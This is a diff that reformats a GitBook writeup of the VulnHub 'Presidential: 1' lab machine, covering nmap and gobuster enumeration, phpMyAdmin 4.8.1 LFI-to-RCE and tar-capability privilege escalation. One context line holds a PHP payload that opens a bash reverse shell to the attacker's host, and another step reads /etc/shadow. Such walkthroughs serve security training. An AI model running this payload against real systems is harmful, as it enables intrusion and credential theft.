@@ -1,22 +1,9 @@
 ---
 description: >-
-  Presidential: 1 VulnHub Linux machine writeup covering Web Enumeration, Information Leakage,
-  Virtual Hosting, Subdomain Enumeration, with practical enumeration, exploitation, foothold,
-  and privilege escalation notes.
+  Presidential: 1 VulnHub Linux machine writeup covering Web Enumeration,
+  Information Leakage, Virtual Hosting, Subdomain Enumeration, with practical
+  enumeration, exploitation, foothold, and privilege e
 icon: linux
-tags:
-  - ctf-writeup
-  - vulnhub
-  - vulnhub-machine
-  - linux
-  - presidential-1
-  - web-enumeration
-  - information-leakage
-  - virtual-hosting
-  - subdomain-enumeration
-  - cracking-hashes-user-pivoting
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -35,6 +22,19 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - vulnhub
+  - vulnhub-machine
+  - linux
+  - presidential-1
+  - web-enumeration
+  - information-leakage
+  - virtual-hosting
+  - subdomain-enumeration
+  - cracking-hashes-user-pivoting
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Presidential: 1 VulnHub Writeup
@@ -50,7 +50,7 @@ Skills:
 * Subdomain Enumeration
 * Abusing phpMyAdmin - LFI to RCE (abusing PHP ID sessions)
 * Cracking Hashes (User Pivoting)
-* Abusing Capabilities (tar cap_dac_read_search+ep) (Privilege Escalation)
+* Abusing Capabilities (tar cap\_dac\_read\_search+ep) (Privilege Escalation)
 {% endhint %}
 
 ## Reconnaissance
@@ -71,8 +71,7 @@ arp-scan -I ens33 --localnet --ignoredups
 
 <figure><img src="../../../.gitbook/assets/image (1933).png" alt=""><figcaption></figcaption></figure>
 
-**Open Port Discovery with Nmap:**/
-Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
+**Open Port Discovery with Nmap:**/ Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.71.145 -oG allPorts
@@ -80,8 +79,7 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.71.145 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1935).png" alt=""><figcaption></figcaption></figure>
 
-**Port Version Scan with Nmap :**/
-Use Nmap to scan service versions and save the output in the "targeted" file:
+**Port Version Scan with Nmap :**/ Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p80,2082 192.168.71.145 -oN targeted
@@ -95,8 +93,7 @@ Using Wappalyzer to determine that the server is using Apache and PHP programmin
 
 <figure><img src="../../../.gitbook/assets/image (1947).png" alt=""><figcaption></figcaption></figure>
 
-**Identify the target version with WhatWeb:**/
-Using WhatWeb to scan the website and identify the version of the machine (Ubuntu) and Apache:
+**Identify the target version with WhatWeb:**/ Using WhatWeb to scan the website and identify the version of the machine (Ubuntu) and Apache:
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1937).png" alt=""><figcaption></figcaption></figure></div>
 
@@ -114,7 +111,7 @@ Explore the site to identify potential users. In this case, two users, Kelly Bow
 
 **Search for directories with Gobuster**
 
-Use Gobuster with a list of directories to find hidden access paths. Identify three directories, one of which, "cgi-bin", presents a potential risk of vulnerability to [shellshock](../../../web-vulnerabilities/shellshock-attack) attack.
+Use Gobuster with a list of directories to find hidden access paths. Identify three directories, one of which, "cgi-bin", presents a potential risk of vulnerability to [shellshock](../../../web-vulnerabilities/shellshock-attack/) attack.
 
 ```bash
 gobuster dir -u http://192.168.71.145/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 20 --add-slash
@@ -184,7 +181,7 @@ Repeat searching for subdomains using a different directory dictionary.
 
 **NCE vulnerability identification in phpMyAdmin**
 
-After discovering that the phpMyAdmin version is vulnerable (4.8.1), use the SearchExploit tool to find corresponding exploits, and identify a [RCE ](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-local-file-inclusion-to-remote-code-execution-lfi-to-rce)(Remote Code Execution) vulnerability.
+After discovering that the phpMyAdmin version is vulnerable (4.8.1), use the SearchExploit tool to find corresponding exploits, and identify a [RCE ](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-local-file-inclusion-to-remote-code-execution-lfi-to-rce/)(Remote Code Execution) vulnerability.
 
 <figure><img src="../../../.gitbook/assets/image (1957).png" alt=""><figcaption></figcaption></figure>
 
@@ -266,7 +263,7 @@ SELECT 'testing';
 select '<?php system("bash -i >& /dev/tcp/192.168.71.128/443 0>&1"); ?>';
 ```
 
-/*/* Access to the machine finally passed:/*/*
+/_/_ Access to the machine finally passed:/_/_
 
 <figure><img src="../../../.gitbook/assets/image (1970).png" alt=""><figcaption></figcaption></figure>
 
@@ -323,7 +320,7 @@ Use the `getcap` command to explore system capabilities. Identify an ability to 
 
 <figure><img src="../../../.gitbook/assets/image (1749).png" alt=""><figcaption></figcaption></figure>
 
-/*/* Capture /etc/shadow file with tar/*/*
+/_/_ Capture /etc/shadow file with tar/_/_
 
 Create a folder in the /tmp directory and include the /etc/shadow file with the following command:
 
